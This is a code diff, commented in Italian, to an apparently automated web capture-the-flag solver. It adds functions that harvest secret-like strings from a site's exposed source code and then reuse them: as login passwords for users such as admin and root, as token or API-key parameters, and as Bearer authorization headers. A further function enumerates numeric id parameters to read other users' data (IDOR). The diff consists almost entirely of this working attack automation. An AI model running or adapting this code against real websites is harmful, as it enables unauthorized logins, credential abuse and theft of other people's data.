@@ -1366,6 +1366,111 @@ def attack_cmd_shell(start, inv, got):
     return got
 
 
+def _harvest_secrets():
+    """Raccoglie candidati-secret dal sorgente letto (SRC_FOUND) in modo GENERALE: valore
+    assegnato a una variabile dal nome 'parlante' (anche leet: s3cr37, p455w0rd) e literali
+    ad alta entropia (chiavi). Nessun valore hardcodato: tutto dal sorgente di QUESTO sito."""
+    out = set(_SRC_SECRETS)
+    named, entropy = [], []
+    for txt in SRC_FOUND.values():
+        for name, val in re.findall(
+                r'''(?i)([a-z_$][\w$]*)\s*[:=]\s*[\'"]([^\'"\n]{3,80})[\'"]''', txt):
+            if re.search(r'(?i)(s[e3]cr|k[e3]y|p[a4]ss|pw|token|auth|h[a4]sh|salt|api|cred|secret|psw)',
+                         name):
+                named.append(val)
+        for lit in re.findall(r'''[\'"]([A-Za-z0-9+/=_.\-]{12,64})[\'"]''', txt):
+            if re.search(r'[A-Z]', lit) and re.search(r'[a-z]', lit) and re.search(r'\d', lit):
+                entropy.append(lit)
+    for v in named + entropy:                        # nome-parlante prima, poi entropia
+        if v not in out:
+            out.add(v)
+    # priorita' ai name-matched; totale limitato per non sparare troppe richieste
+    ordered = list(dict.fromkeys(named + list(_SRC_SECRETS) + entropy))
+    return [s for s in ordered if 3 <= len(s) <= 120][:10]
+
+
+def attack_secret_use(start, inv, got):
+    """Riuso ATTIVO dei secret letti nel sorgente: li prova come PASSWORD di login, come
+    valore di parametri 'token/key/secret/api/auth' e come 'Authorization: Bearer'.
+    Generale: i secret vengono dal sorgente di QUESTO sito, non hardcodati."""
+    secrets = _harvest_secrets()
+    if not secrets:
+        return got
+    grab = _grab(got)
+    sp = urllib.parse.urlsplit(start)
+    base = f"{sp.scheme}://{sp.netloc}/"
+    users = [u for u in (_LOGIN_USER, "admin", "administrator", "root") if u] or ["admin"]
+    cap = [80]
+
+    def req(u, **kw):
+        if cap[0] <= 0:
+            raise _Budget()
+        cap[0] -= 1
+        return http(u, **kw)
+
+    try:
+        # 1) secret come PASSWORD di login (credenziali nascoste nel sorgente)
+        for f in inv["forms"]:
+            if not any(ty == "password" for _, ty, _ in f["fields"]):
+                continue
+            userf = next((n for n, ty, _ in f["fields"] if ty in ("text", "email", "")), None)
+            passf = next((n for n, ty, _ in f["fields"] if ty == "password"), None)
+            for sec in secrets:
+                for u in users:
+                    if cap[0] <= 0:
+                        return got
+                    cap[0] -= 1
+                    data = {n: (u if n == userf else sec if n == passf else v)
+                            for n, ty, v in f["fields"]
+                            if ty not in ("submit", "button", "reset", "image", "file")}
+                    _, hh, bb, _ = _submit(f, data, note="secret-login")
+                    _scan_resp(grab, bb or "", hh, "secret-login")
+                    if got:
+                        return got
+        # 2) secret come token/key in un parametro GET (visto o nome comune)
+        tok = {(bu, k) for (bu, k), _ in inv["params"].items()
+               if re.search(r'(?i)(token|key|secret|api|auth|sig|code|pass)', k)}
+        tok |= {(base, k) for k in ("token", "key", "secret", "api_key", "auth")}
+        for bu, k in tok:
+            for sec in secrets:
+                _, hh, bb, _ = req(bu + ("&" if "?" in bu else "?")
+                                   + urllib.parse.urlencode({k: sec}), note=f"secret ?{k}")
+                _scan_resp(grab, bb or "", hh, f"secret ?{k}")
+                if got:
+                    return got
+        # 3) secret come bearer token
+        for sec in secrets:
+            _, hh, bb, _ = req(start, headers={"Authorization": "Bearer " + sec},
+                               note="secret bearer")
+            _scan_resp(grab, bb or "", hh, "secret bearer")
+            if got:
+                return got
+    except _Budget:
+        return got
+    return got
+
+
+def attack_idor_param(start, inv, got):
+    """IDOR via PARAMETRO GET numerico (?id=5, ?user=3): enumera i vicini cercando i dati
+    ALTRUI con la flag. Solo parametri REALMENTE numerici visti su QUESTO sito."""
+    grab = _grab(got)
+    cap = [160]
+    for (bu, k), v in list(inv["params"].items()):
+        if not re.fullmatch(r'\d{1,7}', (v or "").strip()):
+            continue
+        cur = int(v)
+        for i in list(range(0, 41)) + [cur - 1, cur + 1, cur + 2, cur + 10]:
+            if cap[0] <= 0 or i < 0:
+                continue
+            cap[0] -= 1
+            _, hh, bb, _ = http(bu + ("&" if "?" in bu else "?")
+                                + urllib.parse.urlencode({k: i}), note=f"idor ?{k}={i}")
+            _scan_resp(grab, bb or "", hh, f"idor ?{k}={i}")
+            if got:
+                return got
+    return got
+
+
 def attack_jwt(start, got):
     """Cookie-JWT: forgia alg=none con i claim elevati."""
     grab = _grab(got)
@@ -2392,8 +2497,12 @@ def _auto_solve(start, inv, pages, got):
     for name, fn in (("sorgente esposta (?s/?source/show_source/.phps): leggi + scansiona",
                       lambda: attack_source(start, pages, got)),
                      ("access control / elevazione", lambda: attack_elevate(start, inv, got)),
+                     ("secret dal sorgente -> login/token/bearer (riuso attivo)",
+                      lambda: attack_secret_use(start, inv, got)),
                      ("IDOR / enumerazione id (/<risorsa>/<numero> enumerabile)",
                       lambda: attack_idor(start, pages, got)),
+                     ("IDOR su parametro numerico (?id=N)",
+                      lambda: attack_idor_param(start, inv, got)),
                      ("token/identita' in URL (es. base64(username) -> admin)",
                       lambda: attack_token_identity(start, inv, got)),
                      ("sessione firmata (Rack/Flask/Rails): cracca secret + forgia",
@@ -3293,9 +3402,10 @@ def _deep_analysis(start, pages, inv, got):
     attack_source(start, pages, got)                 # legge + puo' pescare la flag
     if got:
         return got
-    attack_cmd_shell(start, inv, got)                # RIUSO ATTIVO: se un campo esegue
-    if got:                                          # comandi, impara il filtro e legge la flag
-        return got
+    for _active in (attack_cmd_shell, attack_secret_use, attack_idor_param):
+        _active(start, inv, got)                     # RIUSO ATTIVO dei reperti: shell adattiva,
+        if got:                                      # secret->login/token, IDOR su ?id=N
+            return got
     if SRC_FOUND:
         print("\n  [1] SORGENTE LETTO — righe che contano (dalla piu' utile):")
         _print_source(_scan_source(SRC_FOUND), SRC_FOUND)
